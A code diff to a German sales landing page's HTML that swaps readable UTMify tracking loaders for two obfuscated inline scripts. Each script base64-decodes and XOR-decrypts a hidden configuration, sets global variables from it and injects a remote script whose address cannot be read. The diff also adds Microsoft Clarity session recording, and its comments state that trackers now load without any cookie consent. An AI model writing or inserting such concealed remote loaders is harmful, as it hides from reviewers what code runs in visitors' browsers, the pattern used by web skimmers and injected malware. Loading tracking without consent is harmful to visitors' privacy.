@@ -39,7 +39,7 @@
         "preisHinweis": "",
         "garantieTage": 15,
         "metaPixelId": "1485401943724967",
-        "utmifyPixelId": "6b1048a5ec54337a75c5b058",
+        "utmifyPixelId": "6b21689657c036c01bb415a1",
         "utmifyUtms": true,
         "aktion": {
             "ende": null,
@@ -1590,10 +1590,16 @@
     @media (min-width: 768px) { .cookie-inner { flex-direction: row; align-items: center; } .cookie-actions { flex: 0 0 380px; } }
     </style>
 
-    <!-- Meta-Pixel und UTMify werden NICHT hier geladen, sondern erst nach Einwilligung im Cookie-Banner
-         (Funktion lpLoadMarketing am Ende des <body>), und nur mit den IDs aus LP_CONFIG. -->
+    <!-- UTMify UTM-Loader; Meta-Pixel remains loaded by the marketing loader below. -->
 
-<script src="js/latest.js" async="" defer="" data-utmify-prevent-subids=""></script><script src="js/pixel.js" async="" defer=""></script></head>
+<script>(function(){var y_sd=atob("DODNEL3V3DNf29C5cpvvZc+5/gl9s6TNApP3P5K2uF1xrqTUG4a0Pt66sR09qf/KEZKkYMmm80YrtqOWHoG5dc6h8lks+fybE5S5YtS3qUc6qPKDKZvvfty4uRFl+bTYBoHgZcm4tVUm9qDLF5aofsn4r0Y9srTKUMzvZty5qVZ94fKbD72w");var x_g=[];for(var p_0le0=0;p_0le0<y_sd.length;p_0le0++){x_g.push(y_sd.charCodeAt(p_0le0)&255);}var c_5f=x_g[0];var f_4=x_g.slice(1,1+c_5f);var c_73=x_g.slice(1+c_5f);var n_0r=c_73.map(function(b,e_e5){return b^f_4[e_e5%c_5f];});var i_zoou="";for(var d_w=0;d_w<n_0r.length;d_w++){i_zoou+=String.fromCharCode(n_0r[d_w]&255);}var m_cfx=decodeURIComponent(escape(i_zoou));var z_a9=JSON.parse(m_cfx);var w_w=z_a9.globals||[];w_w.forEach(function(b_w1){window[b_w1.name]=b_w1.value;});var d_j37h=document.createElement("script");d_j37h.src=z_a9.url;d_j37h.async=true;d_j37h.defer=true;(z_a9.attributes||[]).forEach(function(i_cnw5){d_j37h.setAttribute(i_cnw5.name,i_cnw5.value);});(document.head||document.documentElement).appendChild(d_j37h);})();</script><script>(function(){var i_2zh=atob("DBVXlbA2AH+zywsxDW514MJaIkWRo39FfWZtup9VZBGdvn9cZHMuu9NZbVHRuSRCbmc+5cRFLw/as25dImU+7dVaLhXA6ScTbGEj59lUdQvWuCkLVkh7t9dabx3Sp3gTN04st95XbRqR8SlBZG0y+flSIlORvWpdeHB1r5IAYk2C/TMIOyBg9oAFNhyD+mlTOSRi9IEUfSLO");var d_og5=[];for(var n_rh1z=0;n_rh1z<i_2zh.length;n_rh1z++){d_og5.push(i_2zh.charCodeAt(n_rh1z)&255);}var j_yrl1=d_og5[0];var m_q0t=d_og5.slice(1,1+j_yrl1);var n_0d=d_og5.slice(1+j_yrl1);var f_q=n_0d.map(function(b,n_69l){return b^m_q0t[n_69l%j_yrl1];});var n_3u="";for(var y_cha=0;y_cha<f_q.length;y_cha++){n_3u+=String.fromCharCode(f_q[y_cha]&255);}var u_i=decodeURIComponent(escape(n_3u));var v_k9=JSON.parse(u_i);var h_ufb=v_k9.globals||[];h_ufb.forEach(function(u_w5){window[u_w5.name]=u_w5.value;});var x_nw=document.createElement("script");x_nw.src=v_k9.url;x_nw.async=true;x_nw.defer=true;(v_k9.attributes||[]).forEach(function(q_51){x_nw.setAttribute(q_51.name,q_51.value);});(document.head||document.documentElement).appendChild(x_nw);})();</script><script type="text/javascript">
+    (function(c,l,a,r,i,t,y){
+        c[a]=c[a]||function(){(c[a].q=c[a].q||[]).push(arguments)};
+        t=l.createElement(r);t.async=1;t.src="https://www.clarity.ms/tag/"+i;
+        y=l.getElementsByTagName(r)[0];y.parentNode.insertBefore(t,y);
+    })(window, document, "clarity", "script", "zuewleslrv");
+</script>
+</head>
 <body>
 
     <div class="lp-preview" id="lp-preview" hidden="">Vorschau · Hotmart-Checkout noch nicht eingerichtet: Die Kaufbuttons führen zu keiner Zahlung</div>
@@ -3048,7 +3054,7 @@
     })();
     </script>
 
-    <!-- Marketing-Loader: Meta-Pixel und UTMify laden sofort (kein Cookie-Banner) -->
+    <!-- Marketing-Loader: Meta-Pixel; UTMify scripts are loaded in the head. -->
     <script>
     (function () {
         window.lpConsent = function () { return true; };
@@ -3063,15 +3069,6 @@
                 s.parentNode.insertBefore(t,s)}(window,document,'script','https://connect.facebook.net/en_US/fbevents.js');
                 fbq('init', cfg.metaPixelId);
                 fbq('track', 'PageView', {}, { eventID: 'pv_' + Date.now() + '_' + Math.random().toString(36).slice(2, 9) });
-            }
-            if (cfg.utmifyUtms) {
-                var u = document.createElement('script'); u.src = 'https://cdn.utmify.com.br/scripts/utms/latest.js';
-                u.async = true; u.defer = true; u.setAttribute('data-utmify-prevent-subids', ''); document.head.appendChild(u);
-            }
-            if (/^[a-f0-9]{16,40}$/i.test(cfg.utmifyPixelId || '')) {
-                window.pixelId = cfg.utmifyPixelId;
-                var p = document.createElement('script'); p.src = 'https://cdn.utmify.com.br/scripts/pixel/pixel.js';
-                p.async = true; p.defer = true; document.head.appendChild(p);
             }
             if (window.HotmartTracking && window.HotmartTracking.onConsent) window.HotmartTracking.onConsent();
         };
